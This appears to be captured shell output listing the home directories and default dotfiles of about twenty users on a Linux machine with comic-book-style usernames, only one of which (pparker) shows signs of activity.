+/home/clang: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/cxavier: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/ekillmonger: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/elensherr: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/hhogan: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/hmccoy: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/jstorm: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/kwagner: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/nfury: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/pparker: Desktop Documents Downloads Music Pictures Public Templates Videos .Xauthority .bash_history .bash_logout .bashrc .cache .config .face .face.icon .icons .local .mozilla .pki .profile .sudo_as_admin_successful .themes .wget-hsts .xsession-errors 
+/home/ppotts: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/rlebeau: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/rrichards: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/slang: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/sstorm: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/sstrange: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/ssummers: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/swilson: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/tstark: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+/home/vfontaine: Desktop Documents Downloads Music Pictures Public Templates Videos .bash_history .bash_logout .bashrc .config .face .face.icon .profile 
+
+===== DONE =====
+
+---
+exit code: 0
